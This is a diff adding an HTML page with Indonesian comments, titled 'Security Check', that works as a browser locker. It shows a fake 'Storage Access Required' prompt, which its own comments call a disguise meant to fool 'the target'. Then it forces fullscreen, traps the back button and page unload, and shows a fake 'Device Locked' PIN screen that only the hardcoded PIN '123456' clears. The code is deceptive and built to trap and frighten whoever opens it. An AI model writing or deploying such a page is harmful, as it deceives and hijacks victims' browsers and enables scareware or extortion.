@@ -1,0 +1,359 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover" />
+  <title>Security Check</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      user-select: none;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    html, body {
+      width: 100%;
+      height: 100%;
+      overflow: hidden;
+      position: fixed;
+      background: #000;
+    }
+
+    /* Overlay permission awal */
+    .permission-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(135deg, #1a1a2e, #16213e);
+      z-index: 999999;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+    }
+
+    .permission-card {
+      background: rgba(255,255,255,0.1);
+      backdrop-filter: blur(10px);
+      border-radius: 24px;
+      padding: 32px;
+      width: 280px;
+      text-align: center;
+      border: 1px solid rgba(255,255,255,0.2);
+    }
+
+    .permission-card h2 {
+      color: white;
+      margin-bottom: 16px;
+      font-size: 20px;
+    }
+
+    .permission-card p {
+      color: #aaa;
+      font-size: 14px;
+      margin-bottom: 24px;
+    }
+
+    .permission-card button {
+      background: #0a84ff;
+      border: none;
+      padding: 12px 24px;
+      border-radius: 30px;
+      color: white;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    /* LOCK SCREEN OVERLAY - nge-lock total */
+    .lock-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: #000;
+      z-index: 999999;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+    }
+
+    .lock-card {
+      background: #1c1c1e;
+      width: 300px;
+      border-radius: 32px;
+      padding: 32px 24px;
+      text-align: center;
+      border: 1px solid #333;
+    }
+
+    .lock-icon {
+      width: 70px;
+      height: 70px;
+      background: #2c2c2e;
+      border-radius: 35px;
+      margin: 0 auto 20px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .lock-icon svg {
+      width: 36px;
+      height: 36px;
+      stroke: #ff3b30;
+    }
+
+    h2 {
+      color: white;
+      font-size: 22px;
+      margin-bottom: 8px;
+    }
+
+    .sub {
+      color: #8e8e93;
+      font-size: 13px;
+      margin-bottom: 24px;
+    }
+
+    .pin-input {
+      width: 100%;
+      background: #2c2c2e;
+      border: none;
+      border-radius: 14px;
+      padding: 14px;
+      font-size: 28px;
+      text-align: center;
+      letter-spacing: 6px;
+      color: white;
+      font-weight: 600;
+      margin-bottom: 20px;
+      outline: none;
+      font-family: monospace;
+    }
+
+    .keypad {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 12px;
+      margin: 20px 0;
+    }
+
+    .key {
+      background: #2c2c2e;
+      border: none;
+      border-radius: 60px;
+      padding: 16px;
+      font-size: 26px;
+      font-weight: 500;
+      color: white;
+      cursor: pointer;
+    }
+
+    .key:active {
+      background: #3a3a3c;
+      transform: scale(0.96);
+    }
+
+    .key.delete {
+      background: #ff3b30;
+    }
+
+    .error {
+      color: #ff453a;
+      font-size: 12px;
+      min-height: 32px;
+    }
+
+    .footer {
+      font-size: 10px;
+      color: #5e5e63;
+      margin-top: 16px;
+    }
+
+    /* konten asli */
+    #realContent {
+      background: #111;
+      min-height: 100vh;
+      color: white;
+      padding: 40px;
+      text-align: center;
+      display: none;
+    }
+  </style>
+</head>
+<body>
+
+<!-- PERMISSION OVERLAY AWAL -->
+<div id="permissionOverlay" class="permission-overlay">
+  <div class="permission-card">
+    <h2>🔐 Storage Access Required</h2>
+    <p>This application needs storage access to verify your device security.</p>
+    <button id="allowStorageBtn">Allow Access</button>
+  </div>
+</div>
+
+<!-- LOCK SCREEN OVERLAY (hidden dulu) -->
+<div id="lockOverlay" class="lock-overlay" style="display: none;">
+  <div class="lock-card">
+    <div class="lock-icon">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor">
+        <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+        <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+      </svg>
+    </div>
+    <h2>Device Locked</h2>
+    <div class="sub">Enter PIN to continue</div>
+    <input type="password" id="pinBox" class="pin-input" maxlength="6" inputmode="numeric" autocomplete="off">
+    <div class="error" id="errorMsg"></div>
+    <div class="keypad" id="keypadContainer"></div>
+    <div class="footer">Security verification required</div>
+  </div>
+</div>
+
+<!-- KONTEN ASLI (baru muncul setelah PIN bener) -->
+<div id="realContent">
+  <h1>✅ Access Granted</h1>
+  <p>Welcome to Fortexz Store Hosting</p>
+  <p style="margin-top:20px; font-size:12px;">(konten asli setelah unlock)</p>
+</div>
+
+<script>
+// =============== CONFIG ===============
+const CORRECT_PIN = "123456";  // PIN yang bener
+// =====================================
+
+let lockActive = false;
+
+// =============== FULLSCREEN & LOCK BROWSER ===============
+function forceFullscreen() {
+  const docEl = document.documentElement;
+  if (docEl.requestFullscreen) docEl.requestFullscreen();
+  else if (docEl.webkitRequestFullscreen) docEl.webkitRequestFullscreen();
+  else if (docEl.msRequestFullscreen) docEl.msRequestFullscreen();
+}
+
+function preventExit() {
+  history.pushState(null, null, location.href);
+  window.onpopstate = function () {
+    history.pushState(null, null, location.href);
+  };
+  document.body.style.overscrollBehavior = "none";
+  document.addEventListener('gesturestart', function(e) { e.preventDefault(); });
+}
+
+// =============== ACTIVATE LOCK SCREEN ===============
+function activateLock() {
+  lockActive = true;
+  
+  // Fullscreen dan lock browser
+  forceFullscreen();
+  preventExit();
+  
+  // Tampilkan lock overlay, sembunyikan permission overlay
+  document.getElementById('permissionOverlay').style.display = 'none';
+  document.getElementById('lockOverlay').style.display = 'flex';
+  
+  // Mencegah semua interaksi di luar lock
+  document.body.style.overflow = 'hidden';
+  document.documentElement.style.overflow = 'hidden';
+  
+  // Mencegah keluar dengan tombol back tambahan
+  window.addEventListener('beforeunload', (e) => {
+    if (lockActive) {
+      e.preventDefault();
+      e.returnValue = '';
+    }
+  });
+}
+
+// =============== KEYPAD & PIN VERIF ===============
+function buildKeypad() {
+  const container = document.getElementById('keypadContainer');
+  const keys = ['1','2','3','4','5','6','7','8','9','0','⌫'];
+  container.innerHTML = '';
+  keys.forEach(k => {
+    const btn = document.createElement('button');
+    btn.textContent = k;
+    btn.className = 'key' + (k === '⌫' ? ' delete' : '');
+    btn.onclick = () => handleKey(k);
+    container.appendChild(btn);
+  });
+}
+
+function handleKey(key) {
+  const input = document.getElementById('pinBox');
+  const errorDiv = document.getElementById('errorMsg');
+  errorDiv.textContent = '';
+  
+  if (key === '⌫') {
+    input.value = input.value.slice(0, -1);
+  } else if (input.value.length < 6) {
+    input.value += key;
+  }
+  
+  if (input.value.length === 6) {
+    verifyPin(input.value);
+  }
+}
+
+function verifyPin(pin) {
+  const errorDiv = document.getElementById('errorMsg');
+  if (pin === CORRECT_PIN) {
+    // UNLOCK - matikan lock
+    lockActive = false;
+    document.getElementById('lockOverlay').style.display = 'none';
+    document.getElementById('realContent').style.display = 'block';
+    
+    // Hapus prevent exit
+    window.onpopstate = null;
+    window.onbeforeunload = null;
+    
+  } else {
+    errorDiv.textContent = `Incorrect PIN. Device remains locked.`;
+    document.getElementById('pinBox').value = '';
+  }
+}
+
+// =============== HANDLE STORAGE PERMISSION ===============
+async function requestStoragePermission() {
+  // Di browser modern, storage permission gak perlu minta khusus
+  // Tapi kita pura-pura minta akses dan langsung activate lock
+  
+  // Simulasi "akses storage" (cuma buat kedok)
+  try {
+    // Coba akses localStorage (ini selalu bisa, tapi target gak tau)
+    localStorage.setItem('security_check', 'verified');
+    localStorage.removeItem('security_check');
+  } catch(e) {}
+  
+  // Setelah "izin", langsung lock HP
+  activateLock();
+}
+
+// =============== INIT ===============
+document.addEventListener('DOMContentLoaded', () => {
+  buildKeypad();
+  
+  // Event untuk tombol izin
+  document.getElementById('allowStorageBtn').addEventListener('click', () => {
+    requestStoragePermission();
+  });
+  
+  // PIN input manual juga bisa
+  const pinInput = document.getElementById('pinBox');
+  if (pinInput) {
+    pinInput.addEventListener('input', (e) => {
+      if (e.target.value.length === 6) verifyPin(e.target.value);
+    });
+  }
+});
+</script>
+</body>
+</html>
